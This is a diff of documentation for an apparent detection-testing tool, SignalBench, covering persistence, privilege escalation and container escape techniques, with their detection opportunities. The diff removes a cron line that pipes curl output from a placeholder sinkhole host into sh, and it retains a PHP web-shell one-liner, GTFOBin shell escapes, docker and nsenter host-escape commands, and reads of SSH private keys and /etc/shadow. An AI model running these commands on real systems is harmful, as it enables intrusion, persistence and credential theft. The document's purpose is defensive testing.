+- RFB protocol session log, mode 0600, never written over an existing file (a kept one gets a new file beside it); cleaned up automatically, also after a run that fails or is interrupted
 
 Detection opportunities:
 - VNC connections on port 5900, RFB 003.008 protocol banner
@@ -1185,188 +1303,149 @@ Detection opportunities:
 ### T1547.002 - Startup Folder
 
 Description:  
-Establishes REAL persistence by creating fully functional .desktop files in the user's XDG autostart directory that will execute commands automatically at user login. This technique creates authentic persistence mechanisms that survive reboots.
+Adds a benign command to the user's real shell startup files and, as root, installs a script in `/etc/profile.d`. The command runs whenever a login or interactive shell starts until cleanup puts the files back.
 
 How it works:
-1. Creates the ~/.config/autostart directory if it doesn't exist
-2. Generates a REAL .desktop file with proper XDG Desktop Entry specification format
-3. Configures Type=Application with valid Exec, Name, and Comment fields
-4. Sets the command to execute automatically when the user logs into their desktop environment
-5. Supports both simple commands and complex shell scripts wrapped with /bin/sh -c
-6. Creates multiple persistence entries with different application names for comprehensive testing
-7. Validates .desktop file syntax to ensure it will be recognised by GNOME, KDE, XFCE environments
-8. Tests autostart functionality by verifying file permissions and directory structure
+1. Makes a private directory, `/tmp/signalbench_boot_<random>/` (0700)
+2. Appends a marked block (`# SignalBench Persistence Test - Session <id>` ... `# End SignalBench Test`) to `~/.bashrc` and `~/.bash_profile`, each saved first. A file that is not there is created; one that is a link, or in a home directory another user can change, is left alone
+3. As root, installs `/etc/profile.d/99-signalbench.sh` (0644); one already there is saved and put back, unless an earlier SignalBench run left it
+4. Sources `~/.bashrc` once with bash to check it still loads
+5. Cleanup puts each file back and removes what the run created; a file that cannot be put back is an error, and its backup is kept
+
+The default command logs to `signalbench_boot.log` in the run's private directory, and only while that directory belongs to the user running it, so nobody else can choose where root's next login writes.
 
 Parameters:
-- `app_name`: Name of the desktop application entry (default: SignalBench Persistence)
-- `command`: Command to execute at startup (default: echo 'SignalBench startup executed' >> /tmp/signalbench_startup.log)
-- `create_multiple`: Whether to create multiple autostart entries with different names (default: false)
-- `hidden`: Whether to set Hidden=true to make entry invisible in autostart managers (default: false)
+- `command`: Command added to the startup files (default: `echo "SignalBench boot: $(date)"` appended to `signalbench_boot.log` in the run's private directory)
 
 Artefacts:
-- .desktop files in ~/.config/autostart directory (cleaned up automatically after execution)
-- Autostart directory structure (cleaned up if created by technique)
+- The block in `~/.bashrc` and `~/.bash_profile` (removed at cleanup)
+- `/etc/profile.d/99-signalbench.sh`, as root (removed at cleanup)
+- `/tmp/signalbench_boot_<random>/` and the backups (removed at cleanup)
 
 Detection opportunities:
-- Monitor .desktop file creation in ~/.config/autostart directory
-- Desktop entry modifications with suspicious Exec commands
-- XDG autostart persistence mechanisms in Linux desktop environments
-- Hidden desktop entries (Hidden=true flag)
-- Unusual application names in autostart directory
-- Shell command wrappers in Exec fields (/bin/sh -c patterns)
+- A new file in `/etc/profile.d/`
+- `~/.bashrc` or `~/.bash_profile` written by a process that is neither an editor nor a package manager
+- Startup files that write to `/tmp`
+- `bash -c "source ~/.bashrc"` from an unusual parent
 
 ### T1053.003 - Cron Job
 
 Description:  
-Creates REAL scheduled persistence by installing actual cron jobs that execute commands at specified intervals. This technique modifies the user's live crontab to establish authentic time-based persistence mechanisms.
+Installs real cron jobs that run a benign command: a file in `/etc/cron.d` as root, and an entry in the user's own crontab. Cron runs them until cleanup removes them.
 
 How it works:
-1. Backs up the current user's crontab using crontab -l
-2. Generates a new cron job entry with realistic scheduling (every 5 minutes, hourly, daily, etc.)
-3. INSTALLS the modified crontab using crontab - to make changes live
-4. Creates multiple cron job variants:
-   - Frequent execution jobs (*/5 * * * * - every 5 minutes)
-   - Stealthy daily jobs (0 3 * * * - 3 AM daily)
-   - Boot-time jobs (@reboot)
-5. Supports both simple commands and complex shell scripts
-6. Validates cron syntax before installation
-7. Tests job installation by querying crontab -l
-8. Creates job output redirection to simulate covert execution (>/dev/null 2>&1)
+1. Makes a private directory, `/tmp/signalbench_cron_<random>/` (0700)
+2. As root, writes `/etc/cron.d/99-signalbench-test` with two jobs run as root: one on `cron_expression` and one `@reboot`. A file already there is saved and put back, unless it is one that an earlier SignalBench run left: that is removed for good
+3. Where `crontab` is installed, saves `crontab -l` and installs it again with one more entry, on the same schedule. If the crontab cannot be read, it is left alone
+4. Lists the crontab again to check the entry is there
+5. Cleanup puts the saved crontab back (or removes it with `crontab -r` if there was none) and removes the cron file. A crontab that cannot be put back is an error, and the saved copy is kept
+
+The default command writes to `signalbench_cron.log` in the run's private directory, never to a path another user could prepare. Neither root nor `crontab` available: the run fails.
 
 Parameters:
-- `cron_expression`: Cron expression for scheduling (default: */5 * * * *)
-- `command`: Command to execute in cron job (default: /tmp/signalbench_persistence.sh)
-- `create_multiple`: Whether to create multiple jobs with different schedules (default: false)
-- `stealth_mode`: Whether to redirect output to /dev/null (default: true)
+- `cron_expression`: Schedule of the jobs (default: `* * * * *`, every minute)
+- `command`: Command the jobs run, as root in `/etc/cron.d` (default: `/bin/echo 'SignalBench cron executed'` appended to `signalbench_cron.log` in the run's private directory)
 
 Artefacts:
-- Modified user crontab (restored automatically during cleanup)
-- Crontab backup file (cleaned up automatically after execution)
-- Cron job entries (removed during cleanup via crontab restoration)
+- `/etc/cron.d/99-signalbench-test`, as root (removed at cleanup)
+- One entry in the user's crontab, marked `# SignalBench Test - Session <id>` (removed at cleanup)
+- `/tmp/signalbench_cron_<random>/` with the saved crontab and the log (removed at cleanup)
 
 Detection opportunities:
-- Monitor crontab command execution (crontab -, crontab -e)
-- Modifications to user crontab files (/var/spool/cron/crontabs/*)
-- Unusual or suspicious cron job entries with frequent execution intervals
-- Commands redirecting output to /dev/null (stealth indicator)
-- Cron jobs executing scripts from /tmp or other writable directories
-- @reboot cron jobs for boot persistence
+- A new file in `/etc/cron.d/` written by a process that is no package manager
+- `crontab -l` followed by `crontab <file>` from one parent
+- Changes in `/var/spool/cron/crontabs/`
+- cron starting `/bin/echo` with output to a path under `/tmp`
+- `@reboot` entries
 
 ### T1543 - Create or Modify System Process
 
-Description:  
-Creates or modifies system services and processes to establish persistence on the system.
+Description:
+Stages one inert systemd, init or rc fixture in a private lab workspace. No
+installation, activation or system configuration change; the run reports
+STAGED_ONLY. Registered through the validation adapter (`src/techniques/validation/mod.rs`), which replaces the legacy implementation; it is not run.
 
 How it works:
-1. Supports multiple service types:
-   - systemd service units
-   - init.d scripts
-   - rc.local entries
-2. Creates actual service definition files
-3. Installs services (if permissions allow) or simulates installation
-4. Attempts to start the service (controlled environment)
-5. Logs all service creation operations
+1. Creates a new private session directory under `workspace_parent`, `signalbench-lab-<run id>/` (mode 0700; `owner.json`, `evidence.json` and `data/`)
+2. Writes one fixture into `data/` by `technique`:
+   `signalbench-fixture.service` (systemd: a oneshot unit whose `ExecStart`
+   is `/bin/true`, described as an inert fixture, not installed),
+   `signalbench-init.fixture` (init) or `rc.local.fixture` (rc), each of the
+   last two `#!/bin/sh`, a comment and `exit 0` (`service_fixture`)
+3. Nothing is registered, reloaded, enabled or started, and no startup file
+   is changed; no process is started
 
 Parameters:
-- `service_type`: Type of service to create (systemd, init.d, rc_local)
-- `service_name`: Name for the service
-- `command`: Command to execute when service runs
-- `output_dir`: Directory to save service files
-- `install`: Whether to attempt installation (requires privileges)
+- `workspace_parent` (default `/tmp`): an existing absolute lab directory, under which the new session directory is made. No symlink, `.` or `..` components; `/`, `/etc`, `/usr`, `/bin`, `/sbin`, `/lib`, `/lib64`, `/boot`, `/proc`, `/sys`, `/dev`, `/run` and the safety module's protected paths are refused
+- `technique` (default `systemd`): the fixture's style, `systemd`, `init` or
+  `rc`; anything else is refused
+- `install_service` (default `false`): must stay `false`; `true` is refused,
+  even with `--force`
+
+Any other parameter (the old `service_type`, `service_name`, `command`, `output_dir` and `install` among them; Voltron's three transport fields aside) is refused before anything runs, dry run included: `T1543 no longer accepts '<name>'; use workspace_parent ...`.
 
 Artefacts:
-- Service definition files (cleaned up automatically)
-- Service installation logs (cleaned up automatically)
-- Installed services (removed during cleanup if installed)
+- The session directory: cleanup removes `data/` and keeps `owner.json` and `evidence.json` for correlation (`--no-cleanup` keeps `data/` too)
 
 Detection opportunities:
-- Creation of new service files
-- Modifications to startup processes
-- Services executing suspicious commands
-- Services with unusual configurations or permissions
+- A unit or init-script file created in a `signalbench-lab-*/data`
+  directory. Rules keyed on `/etc/systemd/system`, `/etc/init.d` or
+  `/etc/rc.local` will not match: nothing is written there
+- `evidence.json` records each phase's operation, status, child PID and exit code -- operations, not sensor receipt or alert generation ([CORTEX-LINUX-VALIDATION.md](CORTEX-LINUX-VALIDATION.md))
 
 ### T1505.003 - Web Shell Deployment
 
 Description:  
-Deploys REAL, functional web shells that can handle HTTP requests and execute commands on Linux-based web servers. This technique creates authentic PHP, JSP, and Python backdoors with actual remote command execution capabilities for comprehensive testing.
+Writes working PHP and Python web shells, with the code patterns scanners look for, into a new private directory. Each file ends before its shell code if a web server does run it. No HTTP request is made and none of the shells is run.
 
 How it works:
-1. Creates web root directory structure (/tmp/www for safe testing)
-2. Deploys REAL PHP web shells with $_GET, $_POST, and $_REQUEST handlers
-3. Implements functional command execution using shell_exec(), system(), and passthru()
-4. Creates JSP web shells with Runtime.getRuntime().exec() for Java environments
-5. Builds Python Flask-based web shells for WSGI applications
-6. Implements multiple web shell variants:
-   - Simple one-liner shells (<?php system($_GET['cmd']); ?>)
-   - Obfuscated shells with base64 encoding
-   - Feature-rich shells with file upload, download, and directory browsing
-7. Sets proper file permissions (644 or 755) to make shells executable by web server
-8. Tests web shell functionality by invoking commands
-9. Creates realistic file names (config.php, admin.php, upload.jsp) to evade detection
+1. Creates a new private 0700 directory: `/tmp/signalbench_webshell_<random>/`, or `signalbench_webshell_<random>/` inside the `web_root` given. A `web_root` must belong to the user running SignalBench and be writable by nobody else; nothing in it is overwritten
+2. Writes three PHP files: `shell_simple.php` (`eval`, `system`, `exec`), `config.php` (function names and commands in base64) and `upload.php` (file upload, `eval`, `passthru`, `shell_exec`)
+3. Writes two Python CGI scripts: `shell.py` (`os.system`, `exec`, `eval`, `subprocess`) and `handler.py` (the same through a class, with `compile` and base64)
+4. Starts each PHP file with `<?php http_response_code(404); exit; ?>` and each Python file with `sys.exit(0)`: the directory is closed to other users, but a server that runs as the user who ran SignalBench could read it
+5. Cleanup removes that directory and nothing else
 
 Parameters:
-- `web_root`: Web server document root directory (default: /tmp/www)
-- `shell_type`: Type of web shell to deploy - php, jsp, python (default: php)
-- `shell_name`: Filename for the web shell (default: config.php)
-- `create_multiple`: Whether to deploy multiple shell variants (default: true)
-- `obfuscate`: Whether to use obfuscation techniques (default: false)
+- `web_root`: Directory in which the run makes its own (default: `/tmp/signalbench_webshell`, used as the name of the new directory)
 
 Artefacts:
-- Web shell files (PHP, JSP, Python) (cleaned up automatically after execution)
-- Web root directory structure (cleaned up automatically)
-- Test command output files (cleaned up automatically)
+- The five files and their directory (removed at cleanup)
 
 Detection opportunities:
-- Monitor web directories (/var/www, /usr/share/nginx, /tmp/www) for suspicious script files
-- File creation in web document roots with common web shell names (shell.php, cmd.php, admin.jsp)
-- PHP files containing dangerous functions (shell_exec, system, passthru, eval)
-- JSP files with Runtime.getRuntime().exec() patterns
-- Unusual web server child processes executing system commands
-- Web application firewall (WAF) detection of command execution patterns
-- File permission changes in web directories
+- PHP files containing `eval($_POST[...])`, `system($_GET[...])` or `base64_decode('c3lzdGVt')`
+- Python files that pass `QUERY_STRING` to `os.system`, `eval` or `exec`
+- Common web shell names (`shell.php`, `upload.php`, `config.php`) created by a process that is no deployment tool
+- File content scanning: these are the signal here. A rule that needs a web server child process will not fire
 
 ### T1098 - Account Manipulation
 
 Description:  
-Performs REAL account manipulation by modifying user account properties, adding SSH keys, and changing group memberships to establish persistent access. This technique makes actual changes to user accounts whilst maintaining 100% safety and reversibility.
+Changes a test account the way an attacker keeps access: an SSH key, another shell, more groups. Needs root. The account is created if it does not exist, and is removed again at cleanup; an existing `signalbench_` or `sb_` account gets every change undone.
 
 How it works:
-1. Creates test user accounts using useradd for manipulation testing
-2. MODIFIES /etc/passwd entries to change user shells and home directories
-3. Injects SSH public keys into authorized_keys files for key-based authentication
-4. Adds users to privileged groups (sudo, wheel, adm) using usermod -aG
-5. Modifies /etc/group directly to add users to multiple groups simultaneously
-6. Changes user account attributes (comment field, UID, GID) for stealth
-7. Creates .ssh directories with proper permissions (700 for directory, 600 for authorized_keys)
-8. Tests SSH key injection by verifying authorized_keys file content
-9. Backs up all modified files before changes for complete restoration
-10. Implements multiple manipulation techniques:
-    - Direct file editing (/etc/passwd, /etc/group, /etc/shadow)
-    - System commands (usermod, gpasswd, chsh)
-    - SSH configuration changes
+1. Refuses any account whose name does not start with `signalbench_` or `sb_`, the operator's own account, and any account with UID 0
+2. Saves shadow-utils' own backups (`/etc/passwd-` and the others), and writes down each change in a private directory before making it
+3. If the account does not exist, `useradd -m -s /bin/bash` creates it. It gets no password. If `/home/<name>` already exists, the run stops before changing anything
+4. Adds an SSH public key to the account's `~/.ssh/authorized_keys`, without following links
+5. Changes its shell with `usermod -s`
+6. Adds it with `usermod -aG` to those of `users`, `cdrom`, `audio` and `video` that exist and that it is not in. No privileged group is used
+7. Cleanup removes the groups, puts the shell back, removes the key and, if the run made the account, deletes it with `userdel -r`. What cannot be put back is an error, and the record of the changes is kept
 
 Parameters:
-- `target_user`: Username to manipulate (default: creates test user signalbench_test)
-- `ssh_key_inject`: Whether to inject SSH public key (default: true)
-- `add_to_groups`: Comma-separated list of groups to add user to (default: sudo,adm)
-- `modify_shell`: New shell to set for user (default: /bin/bash)
-- `backup_files`: Whether to backup files before modification (default: true)
+- `test_username`: Account to change (default: `signalbench_testuser`)
+- `add_ssh_key`: Add an SSH key: `true` or `false` (default: `true`)
+- `modify_shell`: Change the shell: `true` or `false` (default: `true`)
+- `add_to_groups`: Add the account to common groups: `true` or `false` (default: `true`)
 
 Artefacts:
-- Modified /etc/passwd entries (restored automatically during cleanup)
-- Modified /etc/group entries (restored automatically)
-- Injected SSH keys in ~/.ssh/authorized_keys (cleaned up automatically)
-- Test user accounts created (removed automatically during cleanup)
-- Backup files of modified system files (cleaned up automatically)
+- The account and its home directory, if the run created it (removed at cleanup)
+- The key, shell and group changes (undone at cleanup)
+- A private directory in `/tmp` with the record and the backups (removed at cleanup)
 
 Detection opportunities:
-- Monitor usermod, gpasswd, chsh command execution
-- Watch for modifications to /etc/passwd, /etc/group, /etc/shadow files
-- Detect SSH authorized_keys file modifications
-- Monitor user additions to privileged groups (sudo, wheel, root)
-- Track changes to user account attributes (UID, GID, shell, home directory)
-- File integrity monitoring (FIM) alerts on critical system files
-- Unusual .ssh directory creation in user home directories
+- `useradd`, `usermod -s`, `usermod -aG` and `userdel -r` within seconds, from a process that is no configuration management tool
+- Changes to `/etc/passwd`, `/etc/shadow` and `/etc/group`
+- A key added to another user's `authorized_keys` by root
 
 ## PRIVILEGE_ESCALATION Techniques
 
@@ -1376,21 +1455,21 @@ Description:
 Executes REAL sudoers file modification attempts to grant elevated privileges.
 
 How it works:
-1. Creates a temporary sudoers file in the /etc/sudoers.d/ directory
-2. Grants specified privileges to a user
-3. Validates syntax of the sudoers file before installation
+1. Creates the sudoers file in a private 0700 directory and validates it there with visudo
+2. Moves it to /etc/sudoers.d/99-signalbench-test. In force are NOPASSWD rules for commands that change nothing (the target user: id and whoami; www-data: /bin/true); the rules an attacker would add (`NOPASSWD: ALL`, `www-data ... /usr/bin/python3`) are in the file as comments, so no account gains root while it is there
+3. Validates the installed file again
 4. Post-escalation verification: runs `sudo -n id -u` as a child process and logs the observed EUID
 
 Verification phase:
-- Uses shared `verify_command` helper to run `sudo -n id -u` after the sudoers entry is active
+- Runs `sudo -n id -u` after the sudoers entry is active, as the user the rule names (through `runuser` when that is not root): as root it would print 0 whatever the rule says
 - Logs `[T1548.003] [VERIFIED] sudo ok: 0` when the escalation path is confirmed
-- On success, additionally logs `[T1548.003] [CRITICAL] Privilege escalation VERIFIED: sudo ok: 0`
+- If the user the rule names is not root, a success also logs `[T1548.003] [CRITICAL] Privilege escalation VERIFIED: sudo ok: 0`. If it is root, the line reads `[VERIFIED] sudo ok: 0 (was already root -- no escalation)` instead
 - Logs `[T1548.003] [UNVERIFIED] <reason>` when the escalation is not achieved
 - Verification failure does not prevent cleanup
 
 Parameters:
-- `username`: User to grant elevated privileges
-- `privileges`: Privileges to grant (e.g., "ALL=(ALL:ALL) NOPASSWD: ALL")
+- `username`: User the NOPASSWD rule names (default: the operator behind sudo)
+- `test_sudo`: Run `sudo -n whoami` as a test (default: true)
 
 Artefacts:
 - Sudoers file in /etc/sudoers.d/ (cleaned up automatically after execution)
@@ -1425,26 +1504,26 @@ Detection opportunities:
 - Unusual sudo activity from non-privileged users attempting root access
 - CVE-2019-14287 exploitation patterns in authentication logs
 
-### T1548.001 - SUID Binary
+### T1548.001 - SUID Binary Creation
 
 Description:  
 Executes REAL SUID bit setting attempts on binaries for privilege escalation.
 
 How it works:
-1. Creates a small executable file
-2. Sets the SUID bit on the file
+1. Compiles a small C program in a private 0700 directory, /tmp/signalbench_suid_test_<random>/, so only root can run it
+2. Sets the SUID bit and a file capability on it; it opens /etc/shadow and reports how much it read, never what
 3. Simulates how this could be used for privilege escalation
 4. Post-escalation verification: invokes the SUID binary, parses `Effective UID:` from its output, and logs the observed EUID
 
 Verification phase:
 - Uses shared `verify_command` helper to invoke the SUID binary and check for `Effective UID: 0` in its stdout
 - Logs `[T1548.001] [VERIFIED] SUID binary ran with Effective UID: 0` when escalation is confirmed
-- On success, additionally logs `[T1548.001] [CRITICAL] Privilege escalation VERIFIED: SUID binary ran with Effective UID: 0`
+- If SignalBench was not root to begin with, a success also logs `[T1548.001] [CRITICAL] Privilege escalation VERIFIED: SUID binary ran with Effective UID: 0`. As root, which setting the SUID bit for root needs, the line reads `[VERIFIED] ... (was already root -- no escalation)` instead
 - Logs `[T1548.001] [UNVERIFIED] <reason>` when escalation is not achieved
 - Verification failure does not prevent cleanup
 
 Parameters:
-- `target_binary`: Path to create the SUID binary
+- `test_execution`: Run the binary (default: true)
 
 Artefacts:
 - SUID binary file (cleaned up automatically after execution)
@@ -1456,27 +1535,29 @@ Detection opportunities:
 
 ### T1136.001 - Local Account Creation
 
-Description:  
-Adding new privileged users (e.g., via useradd, passwd, or direct /etc/passwd modification).
+Description:
+Creates a REAL local account with sudo-group membership, a password and an SSH key pair, and removes it again at cleanup. Needs root. **This changes the system**: /etc/passwd, /etc/shadow, /etc/group and /etc/gshadow are rewritten by the shadow-utils tools while it runs.
 
 How it works:
-1. Simulates creating new user accounts with elevated privileges
-2. Creates harmless test files that represent user account entries
-3. Does not modify actual system files for safety
-4. Simulates /etc/passwd and /etc/shadow modifications
+1. Saves shadow-utils' own backups (`/etc/passwd-`, `/etc/shadow-` ...) in a private directory, so cleanup can put them back as they were
+2. `useradd -m -u <uid>` creates the account with a home directory, under a uid that no account and no running process (a container's included) has, and `chage -E -1` disables its expiry
+3. `chpasswd` sets the password and `usermod -L` locks the account straight after, so nothing can log in as it; if the lock fails, the account is removed at once With a `password` you give, it can log in for the moment between the two commands
+4. `usermod` adds it to the `sudo` (or `wheel`) group
+5. `ssh-keygen` generates an RSA key pair in its `~/.ssh`
+6. Cleanup ends the account's processes and runs `userdel -r`. An account that is still there afterwards is an error, not a success; so is an error on the way, which removes the account before it is reported
 
 Parameters:
-- `username`: Username for the new account
-- `groups`: Groups to add the user to  
-- `shell`: Default shell for the user
+- `username`: Username for the new account (default: `signalbench_test`)
+- `password`: Password for the new account (default: a random one per run, never logged; the account is locked either way)
 
 Artefacts:
-- Test user account files (cleaned up automatically after execution)
+- The account, its group membership and its home directory (removed at cleanup)
 
 Detection opportunities:
-- Monitor for new user account creation
-- Changes to /etc/passwd, /etc/shadow
-- Unusual useradd/usermod commands
+- `useradd`, `chpasswd`, `usermod -L`, `usermod -aG sudo` and `userdel -r` from a process that is no configuration management tool
+- Changes to /etc/passwd, /etc/shadow, /etc/group and /etc/gshadow
+- An account added to sudo or wheel
+- `ssh-keygen` writing into a new account's `~/.ssh`
 
 ### T1068 - Exploitation for Privilege Escalation
 
@@ -1485,39 +1566,42 @@ Performs both enumeration of local privilege-escalation vectors and active explo
 
 How it works:
 1. Section 0 - CVE-2019-14287 PoC: runs `sudo -n -u#-1 id` (the canonical published PoC). On patched sudo it fails with an authentication error but still produces an auth-log entry showing the unusual `-u#-1` argument; on an unpatched system the EUID returns 0.
-2. Section 1 - SUID enumeration + GTFOBin invocation: enumerates SUID binaries under `/usr/bin`, `/usr/sbin`, `/usr/local/bin`, `/usr/local/sbin`, `/bin`, `/sbin`, then for any binary whose basename matches a known GTFOBin pattern (find, awk, python, python3, perl, env, vim, less) fires the canonical shell-escape invocation through `/bin/sh -c` with `timeout 1` so the spawned shell exits immediately. The exec attempt itself is the telemetry signal.
+2. Section 1 - SUID enumeration + GTFOBin invocation: enumerates SUID binaries under `/usr/bin`, `/usr/sbin`, `/usr/local/bin`, `/usr/local/sbin`, `/bin`, `/sbin`, then for any binary whose basename matches a known GTFOBin pattern (find, awk, python, python3, perl, env, vim, less) fires the canonical shell-escape invocation through `/bin/sh -c` with `timeout 1` so the spawned shell exits immediately. The exec attempt itself is the telemetry signal. Only a program of root's that nobody else can change is started; any other SUID file is listed in the log as skipped.
 3. Section 2 - Systemd unit exploitation: when `/etc/systemd/system` is writable, creates a test service, runs `systemctl daemon-reload`, then attempts `systemctl start`. The created service file is tracked for cleanup.
-4. Section 3 - Writable cron files: enumerates writable cron files under `/etc/crontab`, `/etc/cron.d`, and `/var/spool/cron`, then appends a recognisable beacon line of the form `* * * * * root /bin/sh -c 'curl -s http://<sinkhole>/sb-<session> | sh'` to each one. The original file is backed up first and restored on cleanup.
+4. Section 3 - Writable cron files: enumerates writable cron files under `/etc/crontab`, `/etc/cron.d`, and `/var/spool/cron`, then creates this run's own `/etc/cron.d/signalbench-<session>` with a `curl http://<sinkhole>/sb-<session> -o /dev/null` job on a schedule that never comes (31 February). No existing cron file is changed.
 5. Section 4 - Sudo NOPASSWD exploitation: runs `sudo -n -l` to enumerate permissions, parses NOPASSWD entries, then attempts to execute the safe ones (whoami, id, ls, cat, echo, true, false, pwd) to confirm exploitability.
 6. Section 5 - Docker socket exploitation: when `/var/run/docker.sock` is accessible, runs `docker ps` then `docker run --rm alpine echo` to confirm escape capability.
 7. Section 6 - Kernel version enumeration: reads `/proc/version` and `uname -r` for vulnerable-kernel matching.
 
 Parameters:
+- `log_file`: Path to save the detailed exploitation log
 - `suid_scan`: Enable SUID enumeration and GTFOBin invocation (default: true)
 - `systemd_exploit`: Attempt writable systemd unit exploitation (default: true)
 - `cron_scan`: Enable writable cron enumeration and beacon append (default: true)
 - `sudo_exploit`: Attempt NOPASSWD sudo command execution (default: true)
 - `docker_exploit`: Attempt Docker socket exploitation (default: true)
 - `kernel_check`: Enable kernel version enumeration (default: true)
-- `log_file`: Path to save the detailed exploitation log
+- `hijack_checks`: Enable LD_PRELOAD writability EXPLOITATION, PATH world-writable scan, and direct /etc/sudoers writability test (default: `true`)
 
 Artefacts:
 - Detailed exploitation log (cleaned up automatically after execution)
 - Created systemd service file at `/etc/systemd/system/signalbench-test.service` (removed on cleanup with daemon-reload)
-- Cron file backups under `/tmp/signalbench_cron_backup_*` (restored to original location on cleanup, then removed)
-- The appended cron beacon line in each writable cron file (removed on cleanup by restoring the backup)
+- The run's own cron file `/etc/cron.d/signalbench-<session>` (removed on cleanup)
+- The `alpine` image, if the run had to pull it (removed on cleanup)
 
 Detection opportunities:
 - `sudo` invoked with `-u#-1` or similar negative UID syntax (CVE-2019-14287 PoC fingerprint)
 - Suspicious GTFOBin invocations: `find ... -exec /bin/sh -p \;`, `awk 'BEGIN {system(...)}'`, `python -c 'os.execl("/bin/sh", "sh", "-p"...)'`, `perl -e 'exec "/bin/sh", "-p"...'`
 - Service file creation under `/etc/systemd/system/` followed by `systemctl daemon-reload` and `systemctl start`
-- Append of a cron line containing `curl ... | sh` to `/etc/crontab` or `/etc/cron.d`
+- A new file in `/etc/cron.d` with a `curl` job run as root
 - `sudo -n -l` enumeration followed by NOPASSWD command execution
 - Direct interaction with `/var/run/docker.sock` via the docker CLI or curl
 
-## CONTAINER_ESCAPE Techniques (T1611)
+## PRIVILEGE ESCALATION - Container Escape (T1611)
 
 Container escape techniques detect and simulate methods for breaking out of containerised environments to access the underlying host system. Based on Unit42 research, deepce enumeration capabilities, and MITRE ATT&CK T1611 specifications. These techniques execute real commands to generate EDR/XDR telemetry whilst remaining safe and non-destructive.
+
+They are registered in the privilege_escalation category, so `signalbench category privilege_escalation` selects them; there is no separate container escape category.
 
 ### T1611-SOCK - Docker Socket Escape
 
@@ -1546,20 +1630,21 @@ curl --unix-socket /var/run/docker.sock http://localhost/info       # Docker API
 curl --unix-socket /var/run/docker.sock http://localhost/containers/json  # Container list
 socat - UNIX-CONNECT:/var/run/docker.sock   # Socket connectivity test
 docker pull alpine                          # Pull escape base image
-docker run --rm --privileged -v /:/host alpine /bin/sh -c "echo 'SignalBench...' > /host/tmp/signalbench_socket_escape_marker"  # ACTUAL ESCAPE
+docker run --rm --privileged -v /:/host alpine /bin/sh -c "echo 'SignalBench...' > /host/tmp/signalbench_escape_marker"  # ACTUAL ESCAPE
 ```
 
 Parameters:
 - `socket_path`: Path to Docker socket (default: /var/run/docker.sock)
 - `output_dir`: Directory for enumeration output files
-- `test_api`: Attempt Docker API calls via curl/socat
+- `attempt_pull`: Attempt to pull alpine image via docker pull (default: `true`)
+- `attempt_run`: Attempt privileged container run (will likely fail safely) (default: `true`)
 
 Artefacts:
 - Docker version JSON file (cleaned up automatically after execution)
 - Container list JSON file (cleaned up automatically after execution)
 - Escape simulation script (cleaned up automatically after execution)
 - Socket escape report (cleaned up automatically after execution)
-- Host marker file: /tmp/signalbench_socket_escape_marker (cleaned up automatically)
+- Host marker file: /tmp/signalbench_escape_marker (cleaned up automatically)
 
 XDR Detection Signatures:
 - docker run --privileged with -v /:/host mount pattern
@@ -1607,8 +1692,8 @@ capsh --print                               # Capability enumeration
 lsblk                                       # Block device listing
 fdisk -l                                    # Disk partition information
 blkid                                       # Block device attributes
-mount --bind / /tmp/signalbench_bind_test   # Bind mount attempt
-mount -t tmpfs tmpfs /tmp/signalbench_tmpfs_test  # tmpfs mount attempt
+mount -t tmpfs tmpfs /tmp/signalbench_priv_escape_<random>/mnt_test  # tmpfs mount attempt
+mount --bind / /tmp/signalbench_priv_escape_<random>/mnt_test  # Bind mount attempt
 nsenter --target 1 --mount -- ls /          # Namespace escape attempt
 nsenter --target 1 --uts -- hostname        # UTS namespace probe
 nsenter --target 1 --pid -- ps              # PID namespace probe
@@ -1617,7 +1702,8 @@ nsenter --target 1 --all -- /bin/sh -c "echo 'SignalBench...' > /tmp/signalbench
 
 Parameters:
 - `output_dir`: Directory for capability enumeration output
-- `test_mount`: Attempt test mount operations (requires CAP_SYS_ADMIN)
+- `test_mount`: Attempt test mount operations (requires CAP_SYS_ADMIN) (default: `true`)
+- `test_nsenter`: Attempt nsenter into host namespaces (default: `true`)
 
 Artefacts:
 - Capabilities dump file (cleaned up automatically after execution)
@@ -1643,8 +1729,9 @@ requires the trimmed value to match a known host init binary
 non-empty cmdline alone is not enough -- the container's own PID 1
 cmdline is also non-empty, so the check would otherwise false-positive.
 A matching host init name proves nsenter actually entered the host PID
-namespace. On success it logs `[T1611-PRIV] [VERIFIED] ...` followed by
-`[T1611-PRIV] [CRITICAL] Host filesystem access VERIFIED: ...`; on
+namespace. On success it logs `[T1611-PRIV] [VERIFIED] ...`, followed in a
+container by `[T1611-PRIV] [CRITICAL] Host PID namespace access VERIFIED: ...`
+(on a plain host there is nothing to escape from); on
 failure it logs `[T1611-PRIV] [UNVERIFIED] ...`.
 
 ### T1611-MOUNT - Sensitive Mount Escape
@@ -1671,15 +1758,15 @@ cat /root/.ssh/id_rsa                       # Read SSH private key
 cat /root/.ssh/authorized_keys              # Read SSH authorized keys
 ls -la /hostfs/                             # List host filesystem mount
 ls -la /host/                               # List alternative host mount
-touch /tmp/signalbench_write_test           # Write test in mounted path
-mount --bind / /tmp/signalbench_root_bind   # Bind mount host root
+touch /etc/signalbench_test                 # Write test (also in /root, /var and /tmp)
+mount --bind / /tmp/signalbench_mount_escape_<random>/bind_test  # Bind mount host root
 chroot /host /bin/sh -c "echo 'SignalBench...' > /tmp/signalbench_mount_escape_marker"  # ACTUAL HOST CHROOT
 ```
 
 Parameters:
 - `output_dir`: Directory for mount enumeration output
-- `test_read`: Attempt to read sensitive files from mounted paths
-- `test_write`: Test write access to mounted paths
+- `test_read`: Attempt to read sensitive files from mounted paths (default: `true`)
+- `test_write`: Test write access to mounted paths (default: `true`)
 
 Artefacts:
 - Mount points dump file (cleaned up automatically after execution)
@@ -1696,11 +1783,9 @@ XDR Detection Signatures:
 - Write attempts to host-mounted paths (/host, /hostfs)
 - mount --bind attempts from containers
 - Sensitive file access patterns from container processes
-- ln -s creation of symlinks in /var/log (K8s escape, Unit42)
-- Symlinks pointing to / or /etc from log directories
+- `ln -s` attempts in /var/log to / and /etc/shadow (K8s escape, Unit42). They are issued against a name already taken, so no link is made: a real one was followed by whatever reads /var/log as root (kubelet's /logs, a log shipper)
 - touch tests on /var/log for write access checks
 - find -type l enumeration of symlinks in log paths
-- Symlink traversal attempts via /var/log/signalbench_*
 - K8s hostPath log volume symlink manipulation
 
 Host Access Verification:
@@ -1730,7 +1815,7 @@ How it works:
 2. Mounts cgroup filesystem inside container
 3. Creates new cgroup and enables notify_on_release
 4. CREATES ACTUAL PAYLOAD SCRIPT that writes marker file on host
-5. Writes payload path to release_agent
